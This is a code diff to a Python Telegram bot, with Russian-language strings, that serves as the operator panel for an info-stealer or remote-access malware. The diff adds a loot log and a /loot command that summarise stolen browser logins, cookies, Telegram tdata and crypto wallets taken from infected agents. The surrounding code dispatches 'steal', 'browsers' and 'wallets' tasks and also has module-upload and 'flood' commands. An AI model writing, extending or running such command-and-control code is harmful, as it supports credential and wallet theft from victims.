@@ -155,8 +155,23 @@ class Bot:
             return
         if task["cmd"] in {"screenshot", "steal", "browsers", "wallets"}:
             await self.show_shot(target, task)
+            await self._loot_from_task(task)
             return
         await target.answer(head + f"<pre>{html.escape(self.pretty(task['output'])[:3500]) or '(пусто)'}</pre>")
+
+    async def _loot_from_task(self, task) -> None:
+        """Краткая сводка добычи в историю (без файлов)."""
+        try:
+            rows = await store.parts(task["id"])
+            meta = json.loads(rows[0]) if rows else {}
+        except (ValueError, IndexError):
+            return
+        kind = {"browsers": "браузеры", "steal": "tdata", "wallets": "кошельки"}.get(task["cmd"])
+        if not kind:
+            return
+        bits = [f"{k}={v}" for k, v in (meta.get("counts") or {}).items()] or [
+            f"{k}={meta.get(k)}" for k in ("logins", "cookies", "files") if meta.get(k)]
+        await store.add_loot(task["agent_id"], kind, ", ".join(bits) or "пусто")
 
     async def show_shot(self, target: Message, task) -> None:
         rows = await store.parts(task["id"])
@@ -292,6 +307,16 @@ class Bot:
             f"📦 Пришли следующий файл — он станет модулем «{html.escape(MOD_WAIT['name'])}» "
             f"({MOD_WAIT['kind']}). /cancel — отмена."
         )
+
+    async def cmd_loot(self, msg: Message) -> None:
+        rows = await store.loot(None, 20)
+        if not rows:
+            await msg.answer("Добычи ещё нет")
+            return
+        lines = [f"{time.strftime('%d.%m %H:%M', time.localtime(r['created_at']))} "
+                 f"<code>{html.escape(r['agent_id'][:8])}</code> {html.escape(r['kind'])}: "
+                 f"{html.escape(r['summary'])}" for r in rows]
+        await msg.answer("<b>Собранное</b>\n" + "\n".join(lines)[:3900])
 
     async def cmd_tdata(self, msg: Message) -> None:
         """Разбор tdata: в ответ на zip-файл Telegram и/или /tdata <пароль>."""
@@ -700,6 +725,7 @@ def build_router(bot: Bot) -> Router:
     r.message(Command("module"))(bot.cmd_module)
     r.message(Command("mdelete"))(bot.cmd_mdelete)
     r.message(Command("cancel"))(bot.cmd_cancel)
+    r.message(Command("loot"))(bot.cmd_loot)
     r.message(Command("tdata"))(bot.cmd_tdata)
     r.message(Command("flood"))(bot.cmd_flood)
     r.message(Command("flood_stop"))(bot.cmd_flood_stop)
